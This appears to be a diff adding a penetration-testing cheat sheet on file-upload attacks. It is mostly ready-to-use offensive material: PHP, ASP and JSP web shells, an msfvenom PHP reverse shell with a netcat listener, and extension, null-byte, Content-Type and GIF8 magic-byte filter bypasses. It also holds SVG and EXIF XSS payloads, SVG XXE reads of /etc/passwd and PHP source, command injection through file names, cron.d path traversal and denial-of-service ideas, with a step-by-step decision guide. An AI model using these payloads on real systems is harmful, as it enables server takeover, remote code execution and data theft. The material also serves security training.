@@ -1,0 +1,184 @@
+==================================================================
+FILE UPLOAD ATTACKS -- CHEAT SHEET
+Fingerprinting, shell types, bypass stacking, SVG/XXE
+==================================================================
+
+
+##################################################################
+# 1. FINGERPRINT THE BACK-END LANGUAGE FIRST
+##################################################################
+
+# Try visiting /index.php, /index.asp, /index.aspx, /index.jsp
+# Wappalyzer browser extension -- instant stack identification
+# Response headers: X-Powered-By: PHP/7.4, Server: Apache
+
+# Shell must match back-end language:
+PHP:   <?php system($_REQUEST['cmd']); ?>       # access via ?cmd=id
+PHP:   <?php echo shell_exec($_GET['cmd']); ?>
+ASP:   <% eval request('cmd') %>
+ASPX:  <%@ Page Language="C#" %> + Response.Write(...)
+JSP:   <% Runtime.getRuntime().exec(request.getParameter("cmd")); %>
+
+
+##################################################################
+# 2. WEB SHELL & REVERSE SHELL
+##################################################################
+
+# PHP web shell (simplest):
+echo '<?php system($_REQUEST["cmd"]); ?>' > shell.php
+
+# PHP reverse shell via msfvenom:
+msfvenom -p php/reverse_php LHOST=OUR_IP LPORT=OUR_PORT -f raw > reverse.php
+
+# Catch the connection:
+nc -lvnp OUR_PORT
+
+# Trigger via URL after uploading:
+curl 'http://target/uploads/shell.php?cmd=id'
+
+
+##################################################################
+# 3. BYPASS ESCALATION -- TRY IN ORDER
+##################################################################
+
+# STEP 1: Absent validation
+# Just upload shell.php directly. If it works, done.
+# Find upload path: check page source, try /uploads/ /files/ /images/ /profile_images/
+
+# STEP 2: Client-side validation only
+# Method A (Burp):
+#   Upload any allowed image -> intercept in Burp ->
+#   change filename to shell.php -> replace content with PHP shell -> forward
+# Method B (DevTools F12):
+#   Inspect the file input element -> remove onchange="checkFile(this)"
+#   Also remove accept=".jpg,.png" for a clean file dialog
+
+# STEP 3: Blacklist filter -- fuzz non-blacklisted extensions
+.php2 .php3 .php4 .php5 .php6 .php7
+.phtml .phar .shtml
+.pHp .phP .PHP       # Mixed case -- Windows servers are case-insensitive
+# Fuzz with Burp Intruder using PHP extension wordlists from PayloadsAllTheThings
+
+# STEP 4: Whitelist filter
+shell.jpg.php        # Double ext -- if regex checks CONTAINS not ENDSWITH
+shell.php.jpg        # Reverse -- if Apache FilesMatch executes .php anywhere in name
+shell.php%00.jpg     # Null byte -- PHP<5.5 truncates at %00, stores as shell.php
+shell.php%20.jpg     # Space before ext -- some parsers strip it
+shell.php/.jpg       # Path separator -- some parsers take everything before /
+
+# STEP 5: Type filter (Content-Type / MIME)
+# Content-Type spoof -- change in Burp request:
+Content-Type: image/jpeg    # (while uploading shell.php)
+Content-Type: image/png
+Content-Type: image/gif
+
+# Magic bytes (MIME sniffing bypass) -- prepend to the shell:
+echo 'GIF8<?php system($_REQUEST["cmd"]); ?>' > shell.gif
+# GIF8 = GIF magic bytes -- file looks like a GIF, PHP engine ignores it
+
+# Check magic bytes with:
+xxd shell.gif | head -1    # Should show: 47 49 46 38 (GIF8)
+
+# STACK EVERYTHING -- most effective approach:
+# - Rename to: shell.phtml
+# - Prepend: GIF8
+# - Change Content-Type: image/gif in Burp
+# Defeats: extension filter + MIME filter + Content-Type filter simultaneously
+
+
+##################################################################
+# 4. LIMITED FILE UPLOADS -- SVG / HTML / METADATA ATTACKS
+##################################################################
+
+# When only "safe" formats are allowed, some still enable attacks:
+
+# --- XSS via SVG upload ---
+cat > HTB.svg << 'EOF'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" version="1.1" width="1" height="1">
+    <script type="text/javascript">alert(window.origin);</script>
+</svg>
+EOF
+# Upload HTB.svg -- XSS fires when the SVG is displayed/rendered
+
+# --- XSS via image EXIF metadata ---
+exiftool -Comment=' "><img src=1 onerror=alert(window.origin)>' HTB.jpg
+# If the app displays image metadata, the XSS fires
+
+# --- XXE via SVG -- read server files ---
+cat > xxe.svg << 'EOF'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<svg xmlns="http://www.w3.org/2000/svg">
+  <text y="50">&xxe;</text>
+</svg>
+EOF
+# If the SVG is rendered server-side, /etc/passwd content appears in the output
+
+# --- XXE via SVG -- read PHP source code ---
+cat > xxe_php.svg << 'EOF'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">
+]>
+<svg xmlns="http://www.w3.org/2000/svg">
+  <text y="50">&xxe;</text>
+</svg>
+EOF
+# Decode the base64 output locally:
+echo 'BASE64STRING' | base64 -d
+
+
+##################################################################
+# 5. OTHER UPLOAD ATTACKS
+##################################################################
+
+# Filename injection (if filename passed to an OS command):
+file$(whoami).jpg       # Backtick/subshell in filename -> RCE
+file.jpg||whoami        # OR operator
+file.jpg;whoami         # Semicolon
+
+# Directory traversal in filename:
+../../../etc/cron.d/shell   # Write to arbitrary paths if name unsanitized
+# (URL-encode the slashes if needed: ..%2F..%2Fetc%2Fcron.d%2Fshell)
+
+# DoS attacks:
+# - Upload an extremely large file (fill disk)
+# - Craft a "zip bomb" or "pixel flood" JPG (0xffff x 0xffff dimensions)
+
+
+##################################################################
+# DECISION GUIDE
+##################################################################
+
+No validation at all
+  -> Upload shell.php directly
+
+Only JavaScript validates (front-end check)
+  -> Burp: intercept + rename + replace content
+
+Blacklist blocks .php
+  -> Try .phtml .php5 .php7 .phar
+  -> Try mixed case: pHp
+  -> Fuzz with extension wordlist
+
+Whitelist only allows images
+  -> Double extension: shell.jpg.php
+  -> Null byte (old PHP): shell.php%00.jpg
+  -> Reverse + Apache misconfiguration: shell.php.jpg
+
+Content-Type / MIME checked
+  -> Spoof Content-Type: image/jpeg in Burp
+  -> Add GIF8 magic bytes at start of file
+
+Only SVG/HTML/image allowed, no shell possible
+  -> SVG XSS: embed <script> in SVG
+  -> EXIF XSS: exiftool -Comment='<payload>' img.jpg
+  -> SVG XXE: read /etc/passwd or PHP source via entity
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
